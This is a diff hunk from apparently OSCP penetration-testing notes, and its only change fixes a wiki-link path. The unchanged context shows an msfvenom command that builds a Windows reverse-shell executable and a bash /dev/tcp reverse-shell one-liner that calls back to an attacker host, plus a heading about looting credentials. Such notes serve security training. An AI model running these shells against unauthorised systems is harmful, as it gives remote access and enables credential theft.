@@ -54,7 +54,7 @@ msfvenom -p windows/x64/shell_reverse_tcp LHOST=$LHOST LPORT=4444 -f exe -o rev.
 bash -c 'bash -i >& /dev/tcp/'$LHOST'/4444 0>&1'                       # linux revshell
 ```
 
-→ [[OSCP/Reference/Shells|Shells]] · [[OSCP/Reference/Access-and-Transfers|Access & transfers]] · [[OSCP/03-Initial-Access/README|Web exploitation]] · [[OSCP/Reference/CVE-Reference|CVE reference]]
+→ [[OSCP/Reference/Shells|Shells]] · [[Access-and-Transfers|Access & transfers]] · [[OSCP/03-Initial-Access/README|Web exploitation]] · [[OSCP/Reference/CVE-Reference|CVE reference]]
 
 ## 4 · Stabilize & loot creds
 
